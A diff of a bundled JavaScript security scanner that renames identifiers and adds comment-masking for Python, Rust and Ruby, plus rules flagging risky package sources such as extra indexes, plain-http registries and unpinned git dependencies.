@@ -2358,7 +2358,7 @@ var require_YAMLMap = __commonJS({
       static from(schema, obj, ctx) {
         const { keepUndefined, replacer } = ctx;
         const map2 = new this(schema);
-        const add = (key, value) => {
+        const add3 = (key, value) => {
           if (typeof replacer === "function")
             value = replacer.call(obj, key, value);
           else if (Array.isArray(replacer) && !replacer.includes(key))
@@ -2368,10 +2368,10 @@ var require_YAMLMap = __commonJS({
         };
         if (obj instanceof Map) {
           for (const [key, value] of obj)
-            add(key, value);
+            add3(key, value);
         } else if (obj && typeof obj === "object") {
           for (const key of Object.keys(obj))
-            add(key, obj[key]);
+            add3(key, obj[key]);
         }
         if (typeof schema.sortMapEntries === "function") {
           map2.items.sort(schema.sortMapEntries);
@@ -7708,7 +7708,7 @@ __export(util_exports, {
   defineLazyInternal: () => defineLazyInternal,
   derived: () => derived,
   esc: () => esc,
-  escapeRegex: () => escapeRegex,
+  escapeRegex: () => escapeRegex2,
   explicitlyAborted: () => explicitlyAborted,
   extend: () => extend,
   finalizeIssue: () => finalizeIssue,
@@ -7968,7 +7968,7 @@ function numKeys(data) {
   }
   return keyCount;
 }
-function escapeRegex(str) {
+function escapeRegex2(str) {
   return str.replace(/[.*+?^${}()|[\]\\]/g, "\\$&");
 }
 function clone(inst, def, params) {
@@ -9167,7 +9167,7 @@ var init_regexes = __esm({
     ipv4 = /^(?:(?:25[0-5]|2[0-4][0-9]|1[0-9][0-9]|[1-9][0-9]|[0-9])\.){3}(?:25[0-5]|2[0-4][0-9]|1[0-9][0-9]|[1-9][0-9]|[0-9])$/;
     ipv6 = /^(([0-9a-fA-F]{1,4}:){7}[0-9a-fA-F]{1,4}|([0-9a-fA-F]{1,4}:){1,7}:|([0-9a-fA-F]{1,4}:){1,6}:[0-9a-fA-F]{1,4}|([0-9a-fA-F]{1,4}:){1,5}(:[0-9a-fA-F]{1,4}){1,2}|([0-9a-fA-F]{1,4}:){1,4}(:[0-9a-fA-F]{1,4}){1,3}|([0-9a-fA-F]{1,4}:){1,3}(:[0-9a-fA-F]{1,4}){1,4}|([0-9a-fA-F]{1,4}:){1,2}(:[0-9a-fA-F]{1,4}){1,5}|[0-9a-fA-F]{1,4}:((:[0-9a-fA-F]{1,4}){1,6})|:((:[0-9a-fA-F]{1,4}){1,7}|:))$/;
     mac = (delimiter) => {
-      const escapedDelim = escapeRegex(delimiter ?? ":");
+      const escapedDelim = escapeRegex2(delimiter ?? ":");
       return new RegExp(`^(?:[0-9A-F]{2}${escapedDelim}){5}[0-9A-F]{2}$|^(?:[0-9a-f]{2}${escapedDelim}){5}[0-9a-f]{2}$`);
     };
     cidrv4 = /^((25[0-5]|2[0-4][0-9]|1[0-9][0-9]|[1-9][0-9]|[0-9])\.){3}(25[0-5]|2[0-4][0-9]|1[0-9][0-9]|[1-9][0-9]|[0-9])\/([0-9]|[1-2][0-9]|3[0-2])$/;
@@ -9581,7 +9581,7 @@ var init_checks = __esm({
     });
     $ZodCheckIncludes = /* @__PURE__ */ $constructor("$ZodCheckIncludes", (inst, def) => {
       $ZodCheck.init(inst, def);
-      const escapedRegex = escapeRegex(def.includes);
+      const escapedRegex = escapeRegex2(def.includes);
       const pattern = new RegExp(typeof def.position === "number" ? `^.{${def.position},}${escapedRegex}` : escapedRegex);
       def.pattern = pattern;
       inst._zod.check = (payload) => {
@@ -9600,7 +9600,7 @@ var init_checks = __esm({
     });
     $ZodCheckStartsWith = /* @__PURE__ */ $constructor("$ZodCheckStartsWith", (inst, def) => {
       $ZodCheck.init(inst, def);
-      const pattern = new RegExp(`^${escapeRegex(def.prefix)}.*`);
+      const pattern = new RegExp(`^${escapeRegex2(def.prefix)}.*`);
       def.pattern ?? (def.pattern = pattern);
       inst._zod.check = (payload) => {
         if (payload.value.startsWith(def.prefix))
@@ -9618,7 +9618,7 @@ var init_checks = __esm({
     });
     $ZodCheckEndsWith = /* @__PURE__ */ $constructor("$ZodCheckEndsWith", (inst, def) => {
       $ZodCheck.init(inst, def);
-      const pattern = new RegExp(`.*${escapeRegex(def.suffix)}$`);
+      const pattern = new RegExp(`.*${escapeRegex2(def.suffix)}$`);
       def.pattern ?? (def.pattern = pattern);
       inst._zod.check = (payload) => {
         if (payload.value.endsWith(def.suffix))
@@ -11772,7 +11772,7 @@ var init_schemas = __esm({
       inst._zod.values = valuesSet;
       defineLazyInternal(inst, "pattern", (zod) => {
         const patternValues = getEnumValues(zod.def.entries).filter((k) => propertyKeyTypes.has(typeof k));
-        return new RegExp(patternValues.length ? `^(${patternValues.map((o) => escapeRegex(o.toString())).join("|")})$` : "^[^\\s\\S]$");
+        return new RegExp(patternValues.length ? `^(${patternValues.map((o) => escapeRegex2(o.toString())).join("|")})$` : "^[^\\s\\S]$");
       });
       inst._zod.parse = (payload, _ctx) => {
         const input2 = payload.value;
@@ -11794,7 +11794,7 @@ var init_schemas = __esm({
       inst._zod.values = values;
       defineLazyInternal(inst, "pattern", (zod) => {
         const vals = zod.def.values;
-        return new RegExp(vals.length ? `^(${vals.map((o) => typeof o === "string" ? escapeRegex(o) : o ? escapeRegex(o.toString()) : String(o)).join("|")})$` : "^[^\\s\\S]$");
+        return new RegExp(vals.length ? `^(${vals.map((o) => typeof o === "string" ? escapeRegex2(o) : o ? escapeRegex2(o.toString()) : String(o)).join("|")})$` : "^[^\\s\\S]$");
       });
       inst._zod.parse = (payload, _ctx) => {
         const input2 = payload.value;
@@ -12067,7 +12067,7 @@ var init_schemas = __esm({
           }
           regexParts.push(cleanRegex(source));
         } else if (part === null || primitiveTypes.has(typeof part)) {
-          regexParts.push(escapeRegex(`${part}`));
+          regexParts.push(escapeRegex2(`${part}`));
         } else {
           throw new Error(`Invalid template literal part: ${part}`);
         }
@@ -28377,9 +28377,9 @@ var init_presets = __esm({
 });
 
 // src/policy/evaluate.ts
-import { readFileSync as readFileSync4, existsSync as existsSync4 } from "fs";
+import { readFileSync as readFileSync4, existsSync as existsSync5 } from "fs";
 function loadPolicy(policyPath) {
-  if (!existsSync4(policyPath)) {
+  if (!existsSync5(policyPath)) {
     return { success: false, error: `Policy file not found: ${policyPath}` };
   }
   try {
@@ -28836,7 +28836,7 @@ var init_export = __esm({
 // src/policy/promote.ts
 import { createHash as createHash4 } from "crypto";
 import {
-  existsSync as existsSync5,
+  existsSync as existsSync6,
   mkdirSync as mkdirSync4,
   readFileSync as readFileSync5,
   writeFileSync as writeFileSync4
@@ -28850,7 +28850,7 @@ function promotePolicyPack(options) {
   const manifest = readExportManifest(options.manifestPath);
   const entry = selectPolicyPack(manifest.packs, options.pack);
   const sourceFile = isAbsolute(entry.file) ? entry.file : join7(dirname3(options.manifestPath), entry.file);
-  if (!existsSync5(sourceFile)) {
+  if (!existsSync6(sourceFile)) {
     throw new Error(`Policy file not found: ${sourceFile}`);
   }
   const policyJson = readFileSync5(sourceFile, "utf-8");
@@ -28939,7 +28939,7 @@ function buildPromotionReviewItems(options) {
   ];
 }
 function readExportManifest(manifestPath) {
-  if (!existsSync5(manifestPath)) {
+  if (!existsSync6(manifestPath)) {
     throw new Error(`Policy export manifest not found: ${manifestPath}`);
   }
   const raw = JSON.parse(readFileSync5(manifestPath, "utf-8"));
@@ -29750,7 +29750,7 @@ var init_types3 = __esm({
 });
 
 // src/baseline/compare.ts
-import { readFileSync as readFileSync6, writeFileSync as writeFileSync5, existsSync as existsSync6 } from "fs";
+import { readFileSync as readFileSync6, writeFileSync as writeFileSync5, existsSync as existsSync7 } from "fs";
 import { dirname as dirname4 } from "path";
 import { mkdirSync as mkdirSync5 } from "fs";
 function saveBaseline(findings, score, outputPath) {
@@ -29768,13 +29768,13 @@ function saveBaseline(findings, score, outputPath) {
     }))
   };
   const dir = dirname4(outputPath);
-  if (!existsSync6(dir)) {
+  if (!existsSync7(dir)) {
     mkdirSync5(dir, { recursive: true });
   }
   writeFileSync5(outputPath, JSON.stringify(serialized, null, 2));
 }
 function loadBaseline(baselinePath) {
-  if (!existsSync6(baselinePath)) return null;
+  if (!existsSync7(baselinePath)) return null;
   try {
     const raw = readFileSync6(baselinePath, "utf-8");
     const parsed = JSON.parse(raw);
@@ -29943,7 +29943,7 @@ var init_baseline = __esm({
 // src/action.ts
 import { resolve as resolve4 } from "path";
 import { dirname as dirname5 } from "path";
-import { existsSync as existsSync7 } from "fs";
+import { existsSync as existsSync8 } from "fs";
 import { appendFileSync, mkdirSync as mkdirSync6, writeFileSync as writeFileSync6 } from "fs";
 
 // src/scanner/discovery.ts
@@ -30440,8 +30440,576 @@ function addDiscoveredFile(scanRoot, fullPath, type, files, seenFiles) {
 }
 
 // src/scanner/web-discovery.ts
-import { readFileSync as readFileSync2, readdirSync as readdirSync2, statSync as statSync2 } from "fs";
+import { existsSync as existsSync2, readFileSync as readFileSync2, readdirSync as readdirSync2, statSync as statSync2 } from "fs";
 import { basename as basename2, extname as extname2, join as join2, relative as relative2 } from "path";
+
+// src/rules/lang-source.ts
+function blank(text) {
+  return text.replace(/[^\n]/g, " ");
+}
+function maskPython(content) {
+  let out = "";
+  let i = 0;
+  let depth = 0;
+  while (i < content.length) {
+    const ch = content[i];
+    if (ch === "(" || ch === "[" || ch === "{") depth++;
+    if ((ch === ")" || ch === "]" || ch === "}") && depth > 0) depth--;
+    if (ch === "#") {
+      const end = content.indexOf("\n", i);
+      const stop = end === -1 ? content.length : end;
+      out += blank(content.substring(i, stop));
+      i = stop;
+      continue;
+    }
+    if (ch === '"' || ch === "'") {
+      const triple = content.startsWith(ch.repeat(3), i);
+      const closer = triple ? ch.repeat(3) : ch;
+      let j = i + closer.length;
+      while (j < content.length) {
+        if (content[j] === "\\") {
+          j += 2;
+          continue;
+        }
+        if (content.startsWith(closer, j)) {
+          j += closer.length;
+          break;
+        }
+        if (!triple && content[j] === "\n") break;
+        j++;
+      }
+      const literal2 = content.substring(i, Math.min(j, content.length));
+      if (triple && depth === 0 && isStandaloneString(content, i, i + literal2.length)) {
+        out += blank(literal2);
+      } else {
+        out += literal2;
+      }
+      i += literal2.length;
+      continue;
+    }
+    out += ch;
+    i++;
+  }
+  return out;
+}
+function isStandaloneString(content, start, end) {
+  const lineStart = content.lastIndexOf("\n", start - 1) + 1;
+  const before = content.substring(lineStart, start).replace(/[rRbBuUfF]{0,2}$/, "");
+  const lineEnd = content.indexOf("\n", end);
+  const after = content.substring(end, lineEnd === -1 ? content.length : lineEnd);
+  return before.trim() === "" && /^\s*(?:#.*)?$/.test(after);
+}
+function maskRust(content) {
+  let out = "";
+  let i = 0;
+  while (i < content.length) {
+    const ch = content[i];
+    if (ch === "/" && content[i + 1] === "/") {
+      const end = content.indexOf("\n", i);
+      const stop = end === -1 ? content.length : end;
+      out += blank(content.substring(i, stop));
+      i = stop;
+      continue;
+    }
+    if (ch === "/" && content[i + 1] === "*") {
+      let depth = 1;
+      let j = i + 2;
+      while (j < content.length && depth > 0) {
+        if (content[j] === "/" && content[j + 1] === "*") {
+          depth++;
+          j += 2;
+          continue;
+        }
+        if (content[j] === "*" && content[j + 1] === "/") {
+          depth--;
+          j += 2;
+          continue;
+        }
+        j++;
+      }
+      out += blank(content.substring(i, j));
+      i = j;
+      continue;
+    }
+    const raw = /^b?r(#*)"/.exec(content.substring(i, i + 260));
+    if (raw && !/[A-Za-z0-9_]/.test(content[i - 1] ?? "")) {
+      const closer = `"${raw[1]}`;
+      const end = content.indexOf(closer, i + raw[0].length);
+      const stop = end === -1 ? content.length : end + closer.length;
+      out += content.substring(i, stop);
+      i = stop;
+      continue;
+    }
+    if (ch === '"') {
+      let j = i + 1;
+      while (j < content.length && content[j] !== '"') {
+        j += content[j] === "\\" ? 2 : 1;
+      }
+      out += content.substring(i, j + 1);
+      i = j + 1;
+      continue;
+    }
+    if (ch === "'") {
+      const escaped = /^'\\(?:u\{[0-9A-Fa-f]{1,6}\}|x[0-9A-Fa-f]{2}|.)'/.exec(content.substring(i, i + 14));
+      const plain = /^'[^\\']'/u.exec(content.substring(i, i + 6));
+      const literal2 = escaped?.[0] ?? plain?.[0];
+      if (literal2) {
+        out += literal2;
+        i += literal2.length;
+        continue;
+      }
+    }
+    out += ch;
+    i++;
+  }
+  return maskRustTestModules(out);
+}
+function maskRustTestModules(code) {
+  let out = code;
+  const header = /#\s*\[\s*cfg\s*\(\s*test\s*\)\s*\]\s*(?:#\s*\[[^\]\n]*\]\s*)*(?:pub(?:\([^)]*\))?\s+)?mod\s+\w+\s*\{/g;
+  for (const match of [...code.matchAll(header)]) {
+    const open2 = (match.index ?? 0) + match[0].length - 1;
+    const close = matchingBrace(code, open2);
+    if (close === -1) continue;
+    out = out.substring(0, match.index) + blank(code.substring(match.index ?? 0, close + 1)) + out.substring(close + 1);
+  }
+  return out;
+}
+function matchingBrace(code, open2) {
+  let depth = 0;
+  for (let i = open2; i < code.length; i++) {
+    const ch = code[i];
+    const raw = ch === "r" && !/[A-Za-z0-9_]/.test(code[i - 1] ?? "") ? /^r(#*)"/.exec(code.substring(i, i + 260)) : null;
+    if (raw) {
+      const end = code.indexOf(`"${raw[1]}`, i + raw[0].length);
+      if (end === -1) return -1;
+      i = end + raw[1].length;
+      continue;
+    }
+    if (ch === '"') {
+      let j = i + 1;
+      while (j < code.length && code[j] !== '"') j += code[j] === "\\" ? 2 : 1;
+      i = j;
+      continue;
+    }
+    if (ch === "'") {
+      const literal2 = /^'(?:\\(?:u\{[0-9A-Fa-f]{1,6}\}|x[0-9A-Fa-f]{2}|.)|[^\\'])'/.exec(code.substring(i, i + 14));
+      if (literal2) {
+        i += literal2[0].length - 1;
+        continue;
+      }
+    }
+    if (ch === "{") depth++;
+    if (ch === "}") depth--;
+    if (depth === 0) return i;
+  }
+  return -1;
+}
+function startsRegex(content, i) {
+  const before = content.substring(content.lastIndexOf("\n", i - 1) + 1, i);
+  if (before.trim() === "") return true;
+  if (/(?:[(,=~!|&?:;{[]|\b(?:when|if|unless|and|or|not|return|elsif|while|until|then)\b)\s*$/.test(before)) return true;
+  return /[a-z_]\w*[!?]?\s+$/.test(before) && !/\s/.test(content[i + 1] ?? " ");
+}
+function maskRuby(content) {
+  let out = "";
+  let i = 0;
+  const pendingHeredocs = [];
+  const closers = { "(": ")", "[": "]", "{": "}", "<": ">" };
+  while (i < content.length) {
+    const ch = content[i];
+    if (ch === "\n" && pendingHeredocs.length > 0) {
+      out += ch;
+      let j = i + 1;
+      for (const word of pendingHeredocs.splice(0)) {
+        while (j < content.length) {
+          const end = content.indexOf("\n", j);
+          const line = content.substring(j, end === -1 ? content.length : end);
+          j = end === -1 ? content.length : end + 1;
+          if (line.trim() === word) break;
+        }
+      }
+      out += content.substring(i + 1, j);
+      i = j;
+      continue;
+    }
+    if (ch === "_" && (i === 0 || content[i - 1] === "\n") && /^__END__\r?(?:\n|$)/.test(content.substring(i, i + 9))) {
+      out += blank(content.substring(i));
+      break;
+    }
+    if (ch === "?" && content[i + 1] !== void 0 && !/\s/.test(content[i + 1]) && !/\w/.test(content[i + 2] ?? "") && !/[\w)\]]/.test(content[i - 1] ?? "")) {
+      out += content.substring(i, i + 2);
+      i += 2;
+      continue;
+    }
+    if (ch === "/" && startsRegex(content, i)) {
+      let j = i + 1;
+      let interp = 0;
+      while (j < content.length && content[j] !== "\n") {
+        if (content[j] === "\\") {
+          j += 2;
+          continue;
+        }
+        if (content[j] === "#" && content[j + 1] === "{") {
+          interp++;
+          j += 2;
+          continue;
+        }
+        if (interp > 0 && content[j] === "}") {
+          interp--;
+          j++;
+          continue;
+        }
+        if (interp === 0 && content[j] === "/") {
+          j++;
+          break;
+        }
+        j++;
+      }
+      out += content.substring(i, j);
+      i = j;
+      continue;
+    }
+    if (ch === "=" && (i === 0 || content[i - 1] === "\n") && content.startsWith("=begin", i)) {
+      const endMatch = /\n=end\b[^\n]*/.exec(content.substring(i));
+      const stop = endMatch ? i + endMatch.index + endMatch[0].length : content.length;
+      out += blank(content.substring(i, stop));
+      i = stop;
+      continue;
+    }
+    if (ch === "#") {
+      const end = content.indexOf("\n", i);
+      const stop = end === -1 ? content.length : end;
+      out += blank(content.substring(i, stop));
+      i = stop;
+      continue;
+    }
+    const heredoc = ch === "<" && (i === 0 || /[\s(,=]/.test(content[i - 1])) ? /^<<[~-]?(["'`]?)([A-Za-z_]\w*)\1/.exec(content.substring(i, i + 80)) : null;
+    if (heredoc) {
+      pendingHeredocs.push(heredoc[2]);
+      out += heredoc[0];
+      i += heredoc[0].length;
+      continue;
+    }
+    const percent = ch === "%" ? /^%[qQwWiIxsr]?([([{<|!/])/.exec(content.substring(i, i + 3)) : null;
+    if (percent && !/[\w)\]]\s*$/.test(content.substring(Math.max(0, i - 3), i))) {
+      const open2 = percent[1];
+      const close = closers[open2] ?? open2;
+      let depth = 1;
+      let j = i + percent[0].length;
+      while (j < content.length && depth > 0) {
+        if (content[j] === "\\") {
+          j += 2;
+          continue;
+        }
+        if (content[j] === open2 && close !== open2) depth++;
+        else if (content[j] === close) depth--;
+        j++;
+      }
+      out += content.substring(i, j);
+      i = j;
+      continue;
+    }
+    if (ch === "'" || ch === '"' || ch === "`") {
+      let j = i + 1;
+      let interp = 0;
+      while (j < content.length) {
+        if (content[j] === "\\") {
+          j += 2;
+          continue;
+        }
+        if (ch !== "'" && content[j] === "#" && content[j + 1] === "{") {
+          interp++;
+          j += 2;
+          continue;
+        }
+        if (interp > 0 && content[j] === "}") {
+          interp--;
+          j++;
+          continue;
+        }
+        if (interp === 0 && content[j] === ch) {
+          j++;
+          break;
+        }
+        j++;
+      }
+      out += content.substring(i, j);
+      i = j;
+      continue;
+    }
+    out += ch;
+    i++;
+  }
+  return out;
+}
+function readCallArgs(code, open2, max = 2e3) {
+  let depth = 0;
+  let quote = "";
+  for (let i = open2; i < Math.min(code.length, open2 + max); i++) {
+    const ch = code[i];
+    if (quote) {
+      if (ch === "\\") {
+        i++;
+        continue;
+      }
+      if (ch === quote) quote = "";
+      continue;
+    }
+    if (ch === '"' || ch === "'") {
+      quote = ch;
+      continue;
+    }
+    if (ch === "(" || ch === "[" || ch === "{") depth++;
+    if (ch === ")" || ch === "]" || ch === "}") depth--;
+    if (depth === 0) return code.substring(open2 + 1, i);
+  }
+  return code.substring(open2 + 1, Math.min(code.length, open2 + max));
+}
+function findAll(content, pattern) {
+  const flags = pattern.flags.includes("g") ? pattern.flags : `${pattern.flags}g`;
+  return [...content.matchAll(new RegExp(pattern.source, flags))];
+}
+var cachedContent = null;
+var cachedLineStarts = [];
+function lineNumberAt(content, index) {
+  if (content !== cachedContent) {
+    const starts = [0];
+    for (let i = 0; i < content.length; i++) if (content.charCodeAt(i) === 10) starts.push(i + 1);
+    cachedContent = content;
+    cachedLineStarts = starts;
+  }
+  let low = 0;
+  let high = cachedLineStarts.length - 1;
+  while (low < high) {
+    const mid = low + high + 1 >> 1;
+    if (cachedLineStarts[mid] <= index) low = mid;
+    else high = mid - 1;
+  }
+  return low + 1;
+}
+function lineTextAt(content, index) {
+  const start = content.lastIndexOf("\n", index - 1) + 1;
+  const end = content.indexOf("\n", index);
+  return content.substring(start, end === -1 ? content.length : end);
+}
+function shorten(text, max = 160) {
+  const clean = text.replace(/\s+/g, " ").trim();
+  return clean.length > max ? `${clean.substring(0, max - 3)}...` : clean;
+}
+function makeLangFinding(input2) {
+  return {
+    // Rule + file + position, so two problems in one file stay separate
+    id: `${input2.ruleId}-${input2.file.path}-${input2.index}`,
+    severity: input2.severity,
+    // These are code problems, so they count toward the Web App score
+    category: "webapp",
+    title: input2.title,
+    description: input2.description,
+    file: input2.file.path,
+    // Line number worked out from the position
+    line: lineNumberAt(input2.file.content, input2.index),
+    // The line of code that triggered it, shortened
+    evidence: shorten(lineTextAt(input2.file.content, input2.index)),
+    // Suggested fix (never applied automatically: code changes need a human)
+    fix: { description: input2.fixDescription, before: input2.before, after: input2.after, auto: false }
+  };
+}
+function onePerLine(findings, ruleId) {
+  const seen = /* @__PURE__ */ new Set();
+  return findings.filter((finding) => {
+    const key = `${ruleId}|${finding.file}|${finding.line ?? 0}`;
+    if (seen.has(key)) return false;
+    seen.add(key);
+    return true;
+  });
+}
+
+// src/rules/dependencies.ts
+function fileName(file2) {
+  return (file2.path.split("/").pop() ?? file2.path).toLowerCase();
+}
+function isRequirementsFile(pathOrName) {
+  const path = pathOrName.replace(/\\/g, "/").toLowerCase();
+  const name = path.split("/").pop() ?? path;
+  if (/^(?:requirements|constraints)[\w.-]*\.txt$/.test(name)) return true;
+  return /(?:^|\/)requirements\/[\w.-]+\.txt$/.test(path);
+}
+function add(out, file2, index, severity, title, description, fix, before, after, ruleId) {
+  out.push(makeLangFinding({ ruleId, severity, file: file2, index, title, description, fixDescription: fix, before, after }));
+}
+var packageSourceRule = {
+  id: "webapp-deps-package-source",
+  name: "Packages: risky package sources",
+  description: "Finds --extra-index-url (dependency confusion), plain-http package indexes, --trusted-host, Cargo registries and Gemfile sources over plain http, and Gemfiles with more than one global source.",
+  severity: "high",
+  category: "webapp",
+  check(file2) {
+    if (file2.type !== "web-manifest") return [];
+    const out = [];
+    const name = fileName(file2);
+    const pythonFile = isRequirementsFile(file2.path) || name === "pyproject.toml" || name === "pipfile";
+    if (pythonFile) {
+      for (const match of findAll(file2.content, /^[ \t]*(?:--extra-index-url|extra-index-url|extra_index_urls?)\b[^\n]*/gim)) {
+        add(
+          out,
+          file2,
+          match.index ?? 0,
+          "high",
+          "An extra package index is used (dependency confusion risk)",
+          "With an extra index, pip picks the highest version from either place. Anyone can upload a package with your private package's name and a bigger version number to the public index, and pip will install theirs. This is how many companies were hacked in 2021.",
+          "Use one index (--index-url) that mirrors the public one, or pin each package with --hash",
+          "--extra-index-url https://pypi.mycompany.com/simple",
+          "--index-url https://pypi.mycompany.com/simple  # one source only",
+          "webapp-deps-package-source"
+        );
+      }
+      for (const match of findAll(file2.content, /^[ \t]*(?:--(?:extra-)?index-url|-i|--find-links|-f|url\s*=)\s*["']?http:\/\/[^\n]*|^[ \t]*--trusted-host\b[^\n]*/gim)) {
+        add(
+          out,
+          file2,
+          match.index ?? 0,
+          "high",
+          "Packages are downloaded without HTTPS protection",
+          "Plain http (or --trusted-host, which skips the certificate check) lets anyone on the network swap the package for malware while it downloads.",
+          "Use an https:// index with a valid certificate",
+          "--index-url http://pypi.internal/simple",
+          "--index-url https://pypi.internal/simple",
+          "webapp-deps-package-source"
+        );
+      }
+    }
+    if (name === "gemfile") {
+      for (const match of findAll(file2.content, /^[ \t]*source\s*\(?\s*["']http:\/\/[^\n]*/gm)) {
+        add(
+          out,
+          file2,
+          match.index ?? 0,
+          "high",
+          "Gems are downloaded without HTTPS protection",
+          "Gems fetched over plain http can be swapped for malware by anyone on the network.",
+          "Use https://rubygems.org",
+          'source "http://rubygems.org"',
+          'source "https://rubygems.org"',
+          "webapp-deps-package-source"
+        );
+      }
+      const sources = findAll(file2.content, /^source\s*\(?\s*["'][^"']+["']\s*\)?\s*(?:#.*)?$/gm);
+      if (sources.length > 1) {
+        add(
+          out,
+          file2,
+          sources[1].index ?? 0,
+          "high",
+          "More than one gem source is used for all gems (dependency confusion risk)",
+          "With two global sources, Bundler can pick a public gem that has the same name as your private one, so anyone could upload a fake version.",
+          'Keep one global source and put private gems in a source "..." do ... end block',
+          'source "https://rubygems.org"\nsource "https://gems.mycompany.com"',
+          'source "https://rubygems.org"\nsource "https://gems.mycompany.com" do\n  gem "private-gem"\nend',
+          "webapp-deps-package-source"
+        );
+      }
+    }
+    if (name === "cargo.toml") {
+      for (const match of findAll(file2.content, /^[ \t]*(?:index|registry)\s*=\s*["']http:\/\/[^\n]*/gim)) {
+        add(
+          out,
+          file2,
+          match.index ?? 0,
+          "high",
+          "A Cargo registry is used without HTTPS",
+          "Crates fetched over plain http can be swapped for malware by anyone on the network.",
+          "Use an https:// registry",
+          'index = "http://crates.internal/index"',
+          'index = "https://crates.internal/index"',
+          "webapp-deps-package-source"
+        );
+      }
+    }
+    return out;
+  }
+};
+var unpinnedRule = {
+  id: "webapp-deps-unpinned",
+  name: "Packages: sources that can change under you",
+  description: 'Finds git packages without a fixed commit (Cargo.toml, requirement files, Gemfile) and version = "*" wildcards in Cargo.toml.',
+  severity: "medium",
+  category: "webapp",
+  check(file2) {
+    if (file2.type !== "web-manifest") return [];
+    const out = [];
+    const name = fileName(file2);
+    if (name === "cargo.toml") {
+      for (const match of findAll(file2.content, /^[ \t]*[\w-]+\s*=\s*\{[^}\n]*\bgit\s*=[^}\n]*\}/gm)) {
+        if (/\brev\s*=/.test(match[0])) continue;
+        add(
+          out,
+          file2,
+          match.index ?? 0,
+          "medium",
+          "A crate comes from git without a fixed commit",
+          "A branch or tag can be moved to new code at any time, so the next build may pull in changes nobody reviewed, including malicious ones if that repo is taken over.",
+          'Pin the exact commit with rev = "<commit hash>"',
+          'foo = { git = "https://github.com/x/foo" }',
+          'foo = { git = "https://github.com/x/foo", rev = "3f2a9c1" }',
+          "webapp-deps-unpinned"
+        );
+      }
+      for (const match of findAll(file2.content, /^[ \t]*[\w-]+\s*=\s*(?:\{[^}\n]*\bversion\s*=\s*)?"\*"/gm)) {
+        add(
+          out,
+          file2,
+          match.index ?? 0,
+          "medium",
+          'A crate accepts any version ("*")',
+          "Any future version, including one with breaking or malicious changes, will be used the next time someone builds without a lock file.",
+          'Give a real version range like "1.4"',
+          'serde = "*"',
+          'serde = "1.0"',
+          "webapp-deps-unpinned"
+        );
+      }
+    }
+    if (name === "gemfile") {
+      for (const match of findAll(file2.content, /^[ \t]*gem\s+["'][^"']+["'][^\n]*\b(?:git|github):[^\n]*/gm)) {
+        if (/\bref:/.test(match[0])) continue;
+        add(
+          out,
+          file2,
+          match.index ?? 0,
+          "medium",
+          "A gem comes from git without a fixed commit",
+          "A branch or tag can be moved to new code at any time, so the next bundle install may pull in changes nobody reviewed.",
+          'Pin the exact commit with ref: "<commit hash>"',
+          'gem "foo", git: "https://github.com/x/foo"',
+          'gem "foo", git: "https://github.com/x/foo", ref: "3f2a9c1"',
+          "webapp-deps-unpinned"
+        );
+      }
+    }
+    if (isRequirementsFile(file2.path)) {
+      for (const match of findAll(file2.content, /^[ \t]*(?:-e\s+)?git\+[^\s#]+/gm)) {
+        if (/@[0-9a-f]{40}\b/i.test(match[0])) continue;
+        add(
+          out,
+          file2,
+          match.index ?? 0,
+          "medium",
+          "A package comes from git without a fixed commit",
+          "Without @<commit hash> pip installs whatever the branch or tag points at today, which can change without anyone noticing.",
+          "Add @ and the full commit hash",
+          "git+https://github.com/x/foo.git@main",
+          "git+https://github.com/x/foo.git@3f2a9c1e5b...  # full 40-character hash",
+          "webapp-deps-unpinned"
+        );
+      }
+    }
+    return out;
+  }
+};
+var dependencyRules = [packageSourceRule, unpinnedRule];
+
+// src/scanner/web-discovery.ts
 var SKIPPED_DIRS = /* @__PURE__ */ new Set([
   ".git",
   ".claude",
@@ -30455,6 +31023,12 @@ var SKIPPED_DIRS = /* @__PURE__ */ new Set([
   ".venv",
   "venv",
   "__pycache__",
+  // Installed Python packages (inside virtual environments and system folders)
+  "site-packages",
+  // Python tool caches
+  ".tox",
+  ".mypy_cache",
+  ".pytest_cache",
   "coverage",
   "dist",
   "build",
@@ -30472,7 +31046,21 @@ var SKIPPED_DIRS = /* @__PURE__ */ new Set([
   "cypress"
 ]);
 var CODE_EXTENSIONS = /* @__PURE__ */ new Set([".js", ".cjs", ".mjs", ".ts", ".cts", ".mts", ".jsx", ".tsx"]);
+var PYTHON_EXTENSIONS = /* @__PURE__ */ new Set([".py", ".pyw"]);
+var MANIFEST_NAMES = /* @__PURE__ */ new Set([
+  "cargo.toml",
+  "cargo.lock",
+  "pyproject.toml",
+  "poetry.lock",
+  "uv.lock",
+  "pipfile",
+  "pipfile.lock",
+  "gemfile",
+  "gemfile.lock",
+  "package-lock.json"
+]);
 var MAX_FILE_BYTES = 512 * 1024;
+var MAX_MANIFEST_BYTES = 8 * 1024 * 1024;
 var MAX_FILES = 4e3;
 var MAX_DEPTH = 14;
 function discoverWebAppFiles(rootPath) {
@@ -30496,41 +31084,49 @@ function walk(scanRoot, dirPath, depth, files) {
     const fullPath = join2(dirPath, entry.name);
     if (entry.isDirectory()) {
       if (SKIPPED_DIRS.has(entry.name.toLowerCase())) continue;
+      if (existsSync2(join2(fullPath, "pyvenv.cfg"))) continue;
       walk(scanRoot, fullPath, depth + 1, files);
       continue;
     }
     if (!entry.isFile()) continue;
-    const type = classifyWebFile(entry.name);
+    const relativeForType = toPosixPath(relative2(scanRoot, fullPath));
+    const type = classifyWebFile(entry.name, relativeForType);
     if (type === null) continue;
     const relativePath = toPosixPath(relative2(scanRoot, fullPath));
     if (type === "web-env") {
       files.push({ path: relativePath, type, content: "" });
       continue;
     }
-    const content = readSmallTextFile(fullPath);
+    const content = readSmallTextFile(fullPath, type === "web-manifest" ? MAX_MANIFEST_BYTES : MAX_FILE_BYTES);
     if (content === null) continue;
     files.push({ path: relativePath, type, content });
   }
 }
-function classifyWebFile(fileName) {
-  const name = fileName.toLowerCase();
+function classifyWebFile(fileName2, relativePath = fileName2) {
+  const name = fileName2.toLowerCase();
   const ext = extname2(name);
   if (name === ".gitignore") return "web-gitignore";
   if (isRealEnvFileName(name)) return "web-env";
   if (name.endsWith(".min.js") || name.endsWith(".d.ts")) return null;
   if (/\.(test|spec)\.[cm]?[jt]sx?$/.test(name)) return null;
   if (CODE_EXTENSIONS.has(ext)) return "web-code";
+  if (MANIFEST_NAMES.has(name) || isRequirementsFile(relativePath)) return "web-manifest";
+  if (/^test_[\w-]*\.pyw?$|_test\.pyw?$|^conftest\.py$/.test(name)) return null;
+  if (PYTHON_EXTENSIONS.has(ext)) return "web-python";
+  if (ext === ".rs") return "web-rust";
+  if (/_(?:spec|test)\.rb$/.test(name)) return null;
